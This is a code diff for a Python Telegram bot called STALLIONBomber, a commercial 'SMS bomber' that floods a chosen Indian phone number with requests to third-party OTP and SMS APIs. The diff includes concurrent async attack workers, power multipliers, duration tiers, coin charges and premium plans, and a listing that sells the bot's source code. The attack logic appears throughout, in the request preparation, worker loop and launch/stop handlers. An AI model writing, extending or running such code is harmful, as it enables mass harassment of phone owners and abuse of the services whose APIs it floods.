 # ==========================================
@@ -1017,73 +2087,48 @@ class STALLIONBomber:
         self.active_attacks = {}
         self.db = Database(DB_NAME)
         self.user_states = {}
+        self._session = None
 
-    def is_admin(self, user_id) -> bool:
+    async def get_session(self):
+        if self._session is None or self._session.closed:
+            connector = aiohttp.TCPConnector(
+                limit=MAX_CONCURRENT_REQUESTS * 4,
+                limit_per_host=50,
+                ttl_dns_cache=300,
+                enable_cleanup_closed=True,
+            )
+            self._session = aiohttp.ClientSession(connector=connector)
+        return self._session
+
+    def is_admin(self, user_id):
         return user_id == ADMIN_ID
 
-    def is_premium(self, user_id) -> bool:
+    def is_premium(self, user_id):
         return self.is_admin(user_id) or self.db.is_premium(user_id)
 
-    def get_max_duration(self, user_id) -> int:
+    def get_max_duration(self, user_id):
         if self.is_admin(user_id):
             return OWNER_MAX_DURATION
-        return PREMIUM_DURATION if self.is_premium(user_id) else NORMAL_DURATION
+        if self.is_premium(user_id):
+            return PREMIUM_MAX_DURATION
+        return NORMAL_DURATION
 
-    def load_apis(self):
-        global ALL_APIS
-        ALL_APIS = api_db.get_enabled()
-        logger.info(f"ALL_APIS refreshed: {len(ALL_APIS)} enabled APIs")
-        return ALL_APIS
+    def get_enabled_premium_powers(self):
+        """List of power keys that premium users are allowed to use."""
+        modes = ["100"]
+        if self.db.get_setting("premium_200_enabled", "1") == "1":
+            modes.append("200")
+        if self.db.get_setting("premium_300_enabled", "0") == "1":
+            modes.append("300")
+        return modes
 
-    def _migrate_apis_if_needed(self) -> int:
-        if api_db.apis:
-            return 0
-        try:
-            old_apis = self.db.get_all_apis_legacy()
-            if not old_apis:
-                return 0
-            logger.info(f"Migrating {len(old_apis)} legacy APIs from DB → {API_DATA_FILE}...")
-            migrated = 0
-            for r in old_apis:
-                headers = None
-                body = None
-                if r["headers"]:
-                    try:
-                        headers = json.loads(r["headers"])
-                    except Exception:
-                        headers = None
-                if r["body"]:
-                    try:
-                        body = json.loads(r["body"])
-                    except Exception:
-                        body = None
-                api_db.apis.append({
-                    "id": int(r["id"]),
-                    "name": r["name"] or f"API#{r['id']}",
-                    "url": r["url"],
-                    "method": (r["method"] or "GET").upper(),
-                    "headers": headers,
-                    "body": body,
-                    "enabled": bool(r["enabled"]),
-                    "last_status": r["last_status"],
-                    "last_latency": r["last_latency"],
-                    "created_at": r["created_at"],
-                })
-                migrated += 1
-            api_db.save()
-            logger.info(f"✅ Migrated {migrated} APIs to JSON file")
-            return migrated
-        except Exception as e:
-            logger.error(f"API migration failed: {e}")
-            return 0
-
-    def get_user_power_options(self, user_id) -> list:
+    def get_allowed_powers(self, user_id):
+        """Return list of power keys that this user can select."""
         if self.is_admin(user_id):
-            return list(POWER_MODES.keys())
-        if not self.is_premium(user_id):
-            return ["100"]
-        allowed = self.db.get_user_powers(user_id)
-        return [p for p in allowed if p in POWER_MODES] or ["100"]
+            return ["100", "200", "300", "max"]
+        if self.is_premium(user_id):
+            return self.get_enabled_premium_powers()
+        return ["100"]
 
     def get_api_pool_for_user(self, user_id):
         pool = list(ALL_APIS)
@@ -1098,60 +2143,65 @@ class STALLIONBomber:
 
     def _prepare_request(self, api, phone, duration):
         url = api["url"]
-        method = (api.get("method") or "GET").upper()
-        headers = dict(api.get("headers") or {
-            "User-Agent": ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
-                           "AppleWebKit/537.36 (KHTML, like Gecko) "
-                           "Chrome/120.0.0.0 Safari/537.36")
-        })
+        method = api.get("method", "GET").upper()
+        headers = dict(api.get("headers", {
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+        }))
         data = None
 
-        def replace(text, p):
+        def rp(text):
             if isinstance(text, str):
-                return text.replace("{no}", p).replace("{cc}", "91").replace("{mobile}", p)
+                return text.replace("{no}", phone).replace("{cc}", "91").replace("{mobile}", phone)
             if isinstance(text, dict):
-                return {k: replace(v, p) for k, v in text.items()}
+                return {k: rp(v) for k, v in text.items()}
             if isinstance(text, list):
-                return [replace(i, p) for i in text]
+                return [rp(item) for item in text]
             return text
 
-        url = replace(url, phone)
-        body = api.get("body")
-        if body:
-            data = replace(body, phone)
+        if callable(url):
+            url = url(phone, duration)
+        else:
+            url = rp(url)
+
+        if "data" in api and callable(api["data"]):
+            data = api["data"](phone, duration)
+        elif "body" in api:
+            data = rp(api["body"])
             if isinstance(data, dict):
                 headers.setdefault("Content-Type", "application/json")
+
         return url, method, headers, data
 
-    async def start_bombing(self, user_id, phone, duration, power="100",
-                            username=None, first_name=None):
+    async def start_bombing(self, user_id, phone, duration, power="100"):
         if user_id in self.active_attacks:
             return "⚠️ An attack is already running. Use /stop first."
 
         if self.db.is_number_protected(phone) and not self.is_admin(user_id):
-            self.db.log_activity(user_id, "PROTECTED_BLOCK", f"Blocked +91 {phone}")
+            self.db.log_activity(user_id, "PROTECTED_BLOCK", f"Blocked attempt on +91 {phone}")
             return f"🛡️ This number (+91 {phone}) is protected and cannot be targeted."
 
         is_prem = self.is_premium(user_id)
         is_owner = self.is_admin(user_id)
 
-        if is_owner:
-            if duration < 1 or duration > OWNER_MAX_DURATION:
-                return f"⚠️ Owner duration must be 1–{OWNER_MAX_DURATION} minutes (24h)."
-        elif is_prem:
-            if duration < 1 or duration > PREMIUM_DURATION:
-                return f"⚠️ Duration must be between 1 and {PREMIUM_DURATION} minutes."
-        else:
+        # Duration validation
+        max_dur = self.get_max_duration(user_id)
+        if not is_prem:
             duration = min(duration, NORMAL_DURATION)
+        else:
+            if duration < 1 or duration > max_dur:
+                return f"⚠️ Duration must be between 1 and {max_dur} minutes for your plan."
 
-        allowed_powers = self.get_user_power_options(user_id)
-        if power not in allowed_powers:
+        # Power validation
+        if power not in POWER_MODES:
             power = "100"
         if POWER_MODES[power].get("owner_only") and not is_owner:
             power = "100"
         if POWER_MODES[power].get("vip_only") and not is_prem:
             power = "100"
+        if is_prem and not is_owner and power not in self.get_enabled_premium_powers():
+            power = "100"
 
+        # Coins
         coin_cost = 0
         if not is_prem:
             coin_cost = duration * COIN_COST_PER_MINUTE
@@ -1161,32 +2211,30 @@ class STALLIONBomber:
                     f"❌ <b>Insufficient coins!</b>\n"
                     f"━━━━━━━━━━━━━━━━━━━━\n"
                     f"⏱ Duration: <b>{duration} min</b>\n"
-                    f"💵 Cost: <b>{coin_cost} coins</b> ({COIN_COST_PER_MINUTE}/min)\n"
+                    f"💵 Cost: <b>{coin_cost} coins</b>\n"
                     f"💰 You have: <b>{have} coins</b>\n"
                     f"📊 Need: <b>{coin_cost - have} more</b>\n"
                     f"━━━━━━━━━━━━━━━━━━━━\n"
-                    f"Earn via 🎁 Daily Gift or 🎟 Vouchers.\n"
-                    f"Or upgrade to 💎 Premium for FREE attacks."
+                    f"Earn coins via 🎁 Daily Gift or 🎟 Vouchers.\n"
+                    f"Contact {ADMIN_CONTACT} to buy Premium."
                 )
             if not self.db.deduct_coins(user_id, coin_cost):
                 return "❌ Failed to deduct coins. Try again."
 
         api_pool = self.get_api_pool_for_user(user_id)
-        if not api_pool:
-            if not is_prem and coin_cost > 0:
-                self.db.add_coins(user_id, coin_cost, "coin_refund")
-            return "❌ No APIs configured. Please contact admin " + ADMIN_CONTACT
-
         power_cfg = POWER_MODES[power]
         power_label = power_cfg["label"]
 
+        # Get username for admin panel display
+        user_row = self.db.get_user(user_id)
+        username = user_row["username"] if user_row else None
+
         attack_id = f"atk_{int(time.time())}"
-        now = time.time()
         self.active_attacks[user_id] = {
             "phone": phone,
             "running": True,
-            "start_time": now,
-            "expires_at": now + duration * 60,
+            "start_time": time.time(),
+            "start_dt": datetime.now(),
             "duration": duration,
             "success": 0,
             "failed": 0,
@@ -1194,9 +2242,8 @@ class STALLIONBomber:
             "api_count": len(api_pool),
             "power": power,
             "power_mult": power_cfg["mult"],
-            "user_id": user_id,
             "username": username or "",
-            "first_name": first_name or "",
+            "user_id": user_id,
         }
 
         self.db.record_attack_start(user_id, phone, duration, power_label)
@@ -1207,14 +2254,15 @@ class STALLIONBomber:
 
         cost_line = (
             f"💰 <b>Cost:</b> {coin_cost} coins (Balance: {self.db.get_coins(user_id)})\n"
-            if not is_prem else "💰 <b>Cost:</b> FREE (Premium)\n"
+            if not is_prem
+            else "💰 <b>Cost:</b> FREE (Premium)\n"
         )
-        dur_label = f"{duration} min" if duration < 60 else f"{duration // 60}h {duration % 60}m"
+
         return (
             "🚀 <b>ATTACK LAUNCHED</b>\n"
             "━━━━━━━━━━━━━━━━━━━━\n"
             f"🎯 <b>Target:</b> +91 <code>{phone}</code>\n"
-            f"⏱ <b>Duration:</b> {dur_label}\n"
+            f"⏱ <b>Duration:</b> {duration} min(s)\n"
             f"⚡ <b>Power:</b> {power_label}\n"
             f"🔌 <b>APIs:</b> {len(api_pool)} / {len(ALL_APIS)}\n"
             f"{cost_line}"
@@ -1222,14 +2270,15 @@ class STALLIONBomber:
             "Use /stop at any time to cancel."
         )
 
-    async def stop_bombing(self, user_id):
+    async def stop_bombing(self, user_id, by_admin=False):
         if user_id in self.active_attacks:
             self.active_attacks[user_id]["running"] = False
             stats = self.active_attacks.pop(user_id)
             elapsed = int(time.time() - stats["start_time"])
             self.db.log_activity(
                 user_id, "ATTACK_STOPPED",
-                f"+91 {stats['phone']} | ok={stats['success']} fail={stats['failed']} elapsed={elapsed}s",
+                f"+91 {stats['phone']} | ok={stats['success']} fail={stats['failed']} elapsed={elapsed}s"
+                + (" | stopped by admin" if by_admin else ""),
             )
             return (
                 "🛑 <b>ATTACK STOPPED</b>\n"
@@ -1238,50 +2287,46 @@ class STALLIONBomber:
                 f"✅ <b>Sent:</b> {stats['success']}  |  ❌ <b>Failed:</b> {stats['failed']}\n"
                 f"⏳ <b>Elapsed:</b> {elapsed}s"
             )
-        return "ℹ️ You do not have an active attack running."
+        return "ℹ️ No active attack running for that user."
 
     async def _bomb_worker(self, user_id, phone, duration, api_pool,
-                           power_mult=1, no_sleep=False):
+                            power_mult=1, no_sleep=False):
         end_time = time.time() + (duration * 60)
         semaphore = asyncio.Semaphore(MAX_CONCURRENT_REQUESTS)
 
         try:
-            async with aiohttp.ClientSession() as session:
-                while (
-                    user_id in self.active_attacks
-                    and self.active_attacks[user_id]["running"]
-                    and time.time() < end_time
-                ):
-                    if not api_pool:
-                        await asyncio.sleep(2)
-                        continue
+            session = await self.get_session()
+            while (
+                user_id in self.active_attacks
+                and self.active_attacks[user_id]["running"]
+                and time.time() < end_time
+            ):
+                if not api_pool:
+                    await asyncio.sleep(2)
+                    continue
 
-                    tasks = []
-                    for api in api_pool:
-                        if not self.active_attacks.get(user_id, {}).get("running"):
-                            break
-                        for _ in range(max(1, int(power_mult))):
-                            try:
-                                url, method, headers, data = self._prepare_request(api, phone, duration)
-                                tasks.append(
-                                    self._send_safe_request(
-                                        semaphore, session, url, method, headers, data, user_id
-                                    )
-                                )
-                            except Exception as e:
-                                logger.debug("Skipping API %s: %s", api.get("name", "?"), e)
-
-                    if tasks:
+                tasks = []
+                for api in api_pool:
+                    if not self.active_attacks.get(user_id, {}).get("running"):
+                        break
+                    for _ in range(max(1, int(power_mult))):
                         try:
-                            await asyncio.gather(*tasks, return_exceptions=True)
-                        except Exception:
-                            pass
+                            url, method, headers, data = self._prepare_request(api, phone, duration)
+                            tasks.append(
+                                self._send_safe_request(session, semaphore, url, method, headers, data, user_id)
+                            )
+                        except Exception as e:
+                            logger.debug("Skipping API %s: %s", api.get("name", "unknown"), e)
 
-                    await asyncio.sleep(0)
-                    if no_sleep:
-                        await asyncio.sleep(CYCLE_SLEEP_MAX)
-                    else:
-                        await asyncio.sleep(CYCLE_SLEEP_NORMAL)
+                if tasks:
+                    await asyncio.gather(*tasks, return_exceptions=True)
+
+                if no_sleep:
+                    await asyncio.sleep(0.05)
+                else:
+                    await asyncio.sleep(1.0)
+        except Exception as e:
+            logger.error("Attack worker error: %s", e)
         finally:
             if user_id in self.active_attacks:
                 finished = self.active_attacks.pop(user_id)
@@ -1290,13 +2335,13 @@ class STALLIONBomber:
                     f"+91 {phone} | ok={finished['success']} fail={finished['failed']}",
                 )
 
-    async def _send_safe_request(self, semaphore, session, url, method, headers, data, user_id):
+    async def _send_safe_request(self, session, semaphore, url, method, headers, data, user_id):
         if user_id not in self.active_attacks:
             return
         async with semaphore:
             success = False
             try:
-                timeout = aiohttp.ClientTimeout(total=API_TIMEOUT)
+                timeout = aiohttp.ClientTimeout(total=4)
                 if method == "POST":
                     if isinstance(data, dict):
                         async with session.post(url, headers=headers, json=data, timeout=timeout) as resp:
@@ -1316,83 +2361,46 @@ class STALLIONBomber:
                 else:
                     self.active_attacks[user_id]["failed"] += 1
 
-    async def check_apis_working(self):
-        """Test all APIs, disable broken ones, enable working ones."""
-        apis = api_db.get_all()
-        if not apis:
-            return []
-        results = []
-        async with aiohttp.ClientSession() as session:
-            for api in apis:
-                t0 = time.time()
-                try:
-                    url, method, headers, data = self._prepare_request(api, "9999999999", 1)
-                    timeout = aiohttp.ClientTimeout(total=6)
-                    if method == "POST":
-                        if isinstance(data, dict):
-                            async with session.post(url, headers=headers, json=data, timeout=timeout) as resp:
-                                status = resp.status
-                        else:
-                            async with session.post(url, headers=headers, data=data, timeout=timeout) as resp:
-                                status = resp.status
-                    else:
-                        async with session.get(url, headers=headers, timeout=timeout) as resp:
-                            status = resp.status
-                    latency = int((time.time() - t0) * 1000)
-                    ok = status in (200, 201, 202, 204)
-                    api_db.update_status(api.get("id"), enabled=ok, status=str(status),
-                                         latency=latency, save=False)
-                    results.append({"id": api.get("id"), "name": api.get("name", "API"),
-                                    "ok": ok, "status": status, "latency": latency})
-                except Exception as e:
-                    api_db.update_status(api.get("id"), enabled=False, status="error", save=False)
-                    results.append({"id": api.get("id"), "name": api.get("name", "API"),
-                                    "ok": False, "error": str(e)[:60]})
-        api_db.save()
-        self.load_apis()
-        return results
-
 
 # ==========================================
-# 🛡️ BOOTSTRAP HOSTING
+# 🛡️ ACCESS CONTROL & UI HELPERS
 # ==========================================
 hosting.start_web_server()
 hosting.configure(DB_NAME)
 hosting.restore_on_boot()
 hosting.start_background_workers()
 
-# === FIX: restore a valid main-thread event loop ===
-# hosting.restore_on_boot() / start_background_workers() may call asyncio.run()
-# at import time, which closes and unsets the main thread's event loop.
-# Python 3.12+ then raises "There is no current event loop in thread 'MainThread'"
-# when PTB v20's Application.run_polling() runs.
-try:
-    _boot_loop = asyncio.get_event_loop()
-    if _boot_loop.is_closed():
-        raise RuntimeError("Event loop is closed")
-except RuntimeError:
-    asyncio.set_event_loop(asyncio.new_event_loop())
-# === END FIX ===
-
-api_db = APIDatabase(API_DATA_FILE)
 bomber = STALLIONBomber()
-# ==========================================
-# 🎨 UI HELPERS
-# ==========================================
-def configured_prices() -> dict:
-    return {
-        "10": bomber.db.get_setting("price_10", PREMIUM_PACKAGES["10"]["price"]),
-        "30": bomber.db.get_setting("price_30", PREMIUM_PACKAGES["30"]["price"]),
-        "365": bomber.db.get_setting("price_365", PREMIUM_PACKAGES["365"]["price"]),
-        "bot_src": bomber.db.get_setting("price_bot_src", "₹999"),
-    }
 
 
-def maintenance_on() -> bool:
-    return bomber.db.get_setting("maintenance_mode", "off") == "on"
+async def safe_edit(query, text, reply_markup=None, parse_mode="HTML"):
+    """Try editing message. If it fails (message not modified, too old, etc),
+    fall back to sending a new message silently. Never crashes."""
+    try:
+        await query.edit_message_text(text, reply_markup=reply_markup, parse_mode=parse_mode)
+    except Exception as e:
+        err = str(e).lower()
+        if "message is not modified" in err:
+            return
+        try:
+            await query.message.reply_text(text, reply_markup=reply_markup, parse_mode=parse_mode)
+        except Exception:
+            pass
 
 
-def main_reply_keyboard(user_id: int) -> ReplyKeyboardMarkup:
+def resolve_channel_link(ch):
+    """Best-effort to build a join link for a stored force channel."""
+    link = (ch["invite_link"] or "").strip()
+    if link:
+        return link
+    chat_id = str(ch["chat_id"]).strip()
+    if chat_id.startswith("@"):
+        return f"https://t.me/{chat_id[1:]}"
+    # Numeric ID without invite link - cannot build valid public link
+    return None
+
+
+def main_reply_keyboard(user_id):
     rows = [
         [KeyboardButton("🚀 Launch Attack"), KeyboardButton("🛑 Stop Attack")],
         [KeyboardButton("💎 Premium Plans"), KeyboardButton("💼 Wallet & Coins")],
@@ -1403,11 +2411,11 @@ def main_reply_keyboard(user_id: int) -> ReplyKeyboardMarkup:
     return ReplyKeyboardMarkup(rows, resize_keyboard=True)
 
 
-def main_inline_keyboard(user_id: int) -> InlineKeyboardMarkup:
+def main_inline_keyboard(user_id):
     rows = [
         [
             InlineKeyboardButton("🚀 Launch Attack", callback_data="menu_attack"),
-            InlineKeyboardButton("💎 Premium Plans", callback_data="menu_premium"),
+            InlineKeyboardButton("💎 Premium & Shop", callback_data="menu_premium"),
         ],
         [
             InlineKeyboardButton("💼 Wallet & Coins", callback_data="menu_wallet"),
@@ -1415,7 +2423,7 @@ def main_inline_keyboard(user_id: int) -> InlineKeyboardMarkup:
         ],
         [
             InlineKeyboardButton("🎁 Referral Link", callback_data="menu_referral"),
-            InlineKeyboardButton("🛒 Buy Bot Source", callback_data="menu_buy_src"),
+            InlineKeyboardButton("🏓 Ping", callback_data="menu_ping"),
         ],
     ]
     if bomber.is_admin(user_id):
@@ -1438,26 +2446,24 @@ async def check_force_join(bot, user_id):
             if member.status in ("left", "kicked"):
                 missing.append(ch)
         except Exception as e:
-            logger.warning("Force-join check failed for %s: %s — skipping (bot may not be admin)", chat_id_raw, e)
-            # IMPORTANT: skip this channel instead of blocking the user.
-            # If the bot can't verify, we can't legitimately block the user.
-            continue
+            logger.warning("Force-join check failed for %s: %s", chat_id_raw, e)
+            missing.append(ch)
     return len(missing) == 0, missing
 
 
-def build_force_join_markup(missing_channels) -> InlineKeyboardMarkup:
+def build_force_join_markup(missing_channels):
     buttons = []
     for idx, ch in enumerate(missing_channels, start=1):
         title = ch["title"] or f"Channel {idx}"
-        link = ch["invite_link"] or ""
-        chat_id_str = str(ch["chat_id"])
-        if not link and chat_id_str.startswith("@"):
-            link = f"https://t.me/{chat_id_str.lstrip('@')}"
+        link = resolve_channel_link(ch)
         if link:
             buttons.append([InlineKeyboardButton(f"📢 Join {title}", url=link)])
         else:
+            # Cannot build link - show text info as button (non-clickable-ish)
             buttons.append([InlineKeyboardButton(
-                f"⚠️ {title} (no link — contact admin)", callback_data="verify_join")])
+                f"📢 {title} — ask admin for link",
+                url=f"https://t.me/{ADMIN_CONTACT.lstrip('@')}"
+            )])
     buttons.append([InlineKeyboardButton("✅ Joined — Verify", callback_data="verify_join")])
     return InlineKeyboardMarkup(buttons)
 
@@ -1466,41 +2472,55 @@ async def ensure_user_allowed(update, context):
     user = update.effective_user
     if not user:
         return False
-    uid = user.id
 
-    if maintenance_on() and not bomber.is_admin(uid):
-        msg = bomber.db.get_setting(
-            "maintenance_msg",
-            "🔧 <b>Bot is under maintenance.</b>\nPlease try again later.\n"
-            f"Contact {ADMIN_CONTACT}",
-        )
+    user_id = user.id
+
+    # 1. Maintenance check (owner bypasses)
+    if bomber.db.is_maintenance() and not bomber.is_admin(user_id):
+        text = bomber.db.get_setting("maintenance_msg", DEFAULT_SETTINGS["maintenance_msg"])
         if update.callback_query:
-            await update.callback_query.message.reply_text(msg, parse_mode="HTML")
+            try:
+                await update.callback_query.answer("Maintenance mode active", show_alert=True)
+            except Exception:
+                pass
+            try:
+                await update.callback_query.message.reply_text(text, parse_mode="HTML")
+            except Exception:
+                pass
         elif update.message:
-            await update.message.reply_text(msg, parse_mode="HTML")
+            await update.message.reply_text(text, parse_mode="HTML")
         return False
 
-    if bomber.db.is_banned(uid) and not bomber.is_admin(uid):
-        text = f"🚫 Your account has been banned from using this bot.\nContact {ADMIN_CONTACT}"
+    # 2. Ban check
+    if bomber.db.is_banned(user_id) and not bomber.is_admin(user_id):
+        text = f"🚫 Your account has been banned from using this bot.\n\nContact: {ADMIN_CONTACT}"
         if update.callback_query:
-            await update.callback_query.message.reply_text(text)
+            try:
+                await update.callback_query.message.reply_text(text, parse_mode="HTML")
+            except Exception:
+                pass
         elif update.message:
-            await update.message.reply_text(text)
+            await update.message.reply_text(text, parse_mode="HTML")
         return False
 
-    joined, missing = await check_force_join(context.bot, uid)
+    # 3. Force join check
+    joined, missing = await check_force_join(context.bot, user_id)
     if not joined:
         text = "🔒 Please join our required channel(s) below to continue:"
         markup = build_force_join_markup(missing)
         if update.callback_query:
-            await update.callback_query.message.reply_text(text, reply_markup=markup)
+            try:
+                await update.callback_query.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
+            except Exception:
+                pass
         elif update.message:
-            await update.message.reply_text(text, reply_markup=markup)
+            await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
         return False
+
     return True
 
 
-def format_account_text(user) -> str:
+def format_account_text(user):
     uid = user.id
     is_prem = bomber.is_premium(uid)
     expiry = bomber.db.get_premium_expiry(uid)
@@ -1510,14 +2530,14 @@ def format_account_text(user) -> str:
     total_attacks = row["total_attacks"] if row else 0
 
     if bomber.is_admin(uid):
-        tier_label = "👑 Owner (Unlimited)"
-        attack_label = f"Up to {OWNER_MAX_DURATION // 60}h (24h) | FREE"
-        power_label = "All modes including 🔥 MAX"
+        tier_label = "👑 Admin (Unlimited)"
+        attack_label = f"Custom timer up to {OWNER_MAX_DURATION} min | FREE"
+        power_label = "100% Full API Pool + Owner MAX"
     elif is_prem and expiry:
-        powers = bomber.db.get_user_powers(uid)
         tier_label = f"💎 Premium (Expires {expiry.strftime('%Y-%m-%d %H:%M')})"
-        attack_label = f"Custom timer up to {PREMIUM_DURATION} min | FREE"
-        power_label = ", ".join(f"{p}%" for p in powers) or "100%"
+        attack_label = f"Custom timer up to {PREMIUM_MAX_DURATION} min | FREE attacks"
+        powers = bomber.get_enabled_premium_powers()
+        power_label = f"100% Full API Pool | Modes: {', '.join(p+'%' for p in powers)}"
     else:
         tier_label = "🆓 Free / Normal"
         attack_label = f"{NORMAL_DURATION} min max | {COIN_COST_PER_MINUTE} coins/min"
@@ -1533,34 +2553,43 @@ def format_account_text(user) -> str:
         f"📊 <b>Attack Mode:</b> {attack_label}\n"
         f"🎯 <b>Total Attacks:</b> {total_attacks}\n"
         f"🎁 <b>Completed Referrals:</b> {ref_count}\n"
-        "━━━━━━━━━━━━━━━━━━━━\n"
-        f"📩 Support: {ADMIN_CONTACT}"
+        f"📩 <b>Support:</b> {ADMIN_CONTACT}\n"
+        "━━━━━━━━━━━━━━━━━━━━"
     )
 
 
-def format_premium_plans_text() -> str:
-    prices = configured_prices()
-    lines = ["💎 <b>PREMIUM PLANS & PERKS</b>", "━━━━━━━━━━━━━━━━━━━━"]
-    for key, pkg in PREMIUM_PACKAGES.items():
-        lines.append(f"• <b>{pkg['name']}</b> — <b>{prices[key]}</b> ({pkg['days']} days)")
-    lines.extend([
+def format_premium_plans_text():
+    p10 = bomber.db.get_setting("price_10day", "₹50")
+    p30 = bomber.db.get_setting("price_30day", "₹150")
+    p365 = bomber.db.get_setting("price_365day", "₹500")
+    psrc = bomber.db.get_setting("price_bot_src", "₹2000")
+
+    lines = [
+        "💎 <b>PREMIUM PLANS & SHOP</b>",
         "━━━━━━━━━━━━━━━━━━━━",
-        "✨ <b>What You Unlock:</b>",
-        f"• Custom attack timer up to {PREMIUM_DURATION} min",
+        f"• <b>🔥 10 Days Storm</b> — <b>{p10}</b> (10 days)",
+        f"• <b>⚡ 30 Days Nuclear</b> — <b>{p30}</b> (30 days)",
+        f"• <b>☢️ 365 Days Atomic</b> — <b>{p365}</b> (365 days)",
+        "━━━━━━━━━━━━━━━━━━━━",
+        "✨ <b>Premium Perks:</b>",
+        f"• Custom attack timer up to {PREMIUM_MAX_DURATION} min",
         "• 100% full API power (vs 50% on Free)",
         "• 🆓 FREE attacks (no coin cost)",
-        "• ⚡ 200% / ⚡⚡ 300% power (when admin enables)",
+        f"• ⚡ Power multipliers depending on admin settings",
         "",
-        f"💡 Invite 1 friend via your referral link to earn {REFERRAL_REWARD_HOURS}h Premium free!",
-        f"📩 Contact {ADMIN_CONTACT} to activate a plan.",
-    ])
+        "🛒 <b>OTHER ITEMS:</b>",
+        f"• <b>💻 BUY THIS BOT SOURCE CODE</b> — <b>{psrc}</b>",
+        "",
+        f"💡 <i>Earn free premium: invite 1 friend = +{REFERRAL_REWARD_HOURS}h</i>",
+        f"📩 Purchase contact: {ADMIN_CONTACT}",
+    ]
     return "\n".join(lines)
 
 
 # ==========================================
-# 🎮 USER HANDLERS
+# 🎮 USER COMMANDS
 # ==========================================
-async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def start(update, context):
     user = update.effective_user
     if not user:
         return
@@ -1595,76 +2624,54 @@ async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     welcome_text = (
         f"👋 Welcome, <b>{user.first_name or 'User'}</b>!\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
-        "⚡ Fast, clean, and structured control panel.\n"
+        "⚡ Fast, clean, structured control panel.\n"
         f"🔌 Loaded APIs: <b>{len(ALL_APIS)}</b>\n"
         f"💰 Your Coins: <b>{coins}</b>\n"
+        f"📩 Support: {ADMIN_CONTACT}\n"
         "━━━━━━━━━━━━━━━━━━━━\n"
         "Choose an action below:"
     )
+
     if update.callback_query:
-        await update.callback_query.edit_message_text(
-            welcome_text, reply_markup=main_inline_keyboard(user.id), parse_mode="HTML")
+        await safe_edit(update.callback_query, welcome_text, main_inline_keyboard(user.id))
     else:
-        await update.message.reply_text(
-            welcome_text, reply_markup=main_reply_keyboard(user.id), parse_mode="HTML")
-        await update.message.reply_text(
-            "Quick Menu:", reply_markup=main_inline_keyboard(user.id))
+        await update.message.reply_text(welcome_text, reply_markup=main_reply_keyboard(user.id), parse_mode="HTML")
+        await update.message.reply_text("Quick Menu:", reply_markup=main_inline_keyboard(user.id))
 
 
-async def show_attack_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
+async def show_attack_menu(update, context):
     user_id = update.effective_user.id
     if not await ensure_user_allowed(update, context):
         return
+
     is_prem = bomber.is_premium(user_id)
     is_owner = bomber.is_admin(user_id)
 
-    if is_owner:
+    if is_prem:
+        max_dur = OWNER_MAX_DURATION if is_owner else PREMIUM_MAX_DURATION
         rows = [
             [
-                InlineKeyboardButton("5 Min", callback_data="dur_5"),
                 InlineKeyboardButton("15 Min", callback_data="dur_15"),
                 InlineKeyboardButton("30 Min", callback_data="dur_30"),
-            ],
-            [
                 InlineKeyboardButton("60 Min", callback_data="dur_60"),
-                InlineKeyboardButton("🔥 24 Hours (MAX)", callback_data="dur_1440"),
             ],
-            [
-                InlineKeyboardButton(f"✏️ Custom (1–{OWNER_MAX_DURATION})", callback_data="dur_custom"),
-            ],
-            [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
-        ]
-        text = (
-            "🚀 <b>LAUNCH ATTACK (OWNER MODE)</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━\n"
-            f"👑 Max duration: <b>{OWNER_MAX_DURATION} minutes (24h)</b>\n"
-            "🔥 Use ⚡ MAX power for non-stop 300% attack.\n"
-        )
-    elif is_prem:
-        rows = [
-            [
-                InlineKeyboardButton("5 Min", callback_data="dur_5"),
-                InlineKeyboardButton("15 Min", callback_data="dur_15"),
-                InlineKeyboardButton("30 Min", callback_data="dur_30"),
-            ],
-            [
-                InlineKeyboardButton("60 Min", callback_data="dur_60"),
-                InlineKeyboardButton(f"✏️ Custom (1–{PREMIUM_DURATION})", callback_data="dur_custom"),
-            ],
+            [InlineKeyboardButton(f"✏️ Custom Timer (1–{max_dur} Min)", callback_data="dur_custom")],
             [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
         ]
         text = (
             "🚀 <b>LAUNCH ATTACK (PREMIUM MODE)</b>\n"
             "━━━━━━━━━━━━━━━━━━━━\n"
-            f"Max duration: <b>{PREMIUM_DURATION} minutes</b>\n"
-            "Pick a preset or enter a custom timer.\n"
+            f"Max duration for you: <b>{max_dur} minutes</b>\n"
+            "Select a preset or enter custom timer.\n"
+            "Next: choose your ⚡ power multiplier."
         )
     else:
         coins = bomber.db.get_coins(user_id)
         cost = NORMAL_DURATION * COIN_COST_PER_MINUTE
         rows = [
-            [InlineKeyboardButton(f"⏱ {NORMAL_DURATION} Min ({cost} coins)",
-                                  callback_data=f"dur_{NORMAL_DURATION}")],
+            [InlineKeyboardButton(
+                f"⏱ {NORMAL_DURATION} Min ({cost} coins)",
+                callback_data=f"dur_{NORMAL_DURATION}")],
             [InlineKeyboardButton("💼 Earn Coins", callback_data="menu_wallet")],
             [InlineKeyboardButton("💎 Upgrade for Custom Timer", callback_data="menu_premium")],
             [InlineKeyboardButton("⬅️ Back", callback_data="menu_home")],
@@ -1675,95 +2682,76 @@ async def show_attack_menu(update: Update, context: ContextTypes.DEFAULT_TYPE):
             f"⏱ Max Duration: <b>{NORMAL_DURATION} minutes</b>\n"
             f"💵 Attack Cost: <b>{cost} coins</b> ({COIN_COST_PER_MINUTE}/min)\n"
             f"💰 Your Balance: <b>{coins} coins</b>\n"
-            "⚡ API Power: <b>50%</b>\n"
-            "━━━━━━━━━━━━━━━━━━━━"
+            f"⚡ API Power: <b>50%</b>"
         )
 
     markup = InlineKeyboardMarkup(rows)
     if update.callback_query:
-        await update.callback_query.edit_message_text(text, reply_markup=markup, parse_mode="HTML")
+        await safe_edit(update.callback_query, text, markup)
     else:
         await update.message.reply_text(text, reply_markup=markup, parse_mode="HTML")
 
 
-async def show_power_menu(update: Update, context: ContextTypes.DEFAULT_TYPE, duration: int):
+async def show_power_menu(update, context, duration):
     user_id = update.effective_user.id
-    options = bomber.get_user_power_options(user_id)
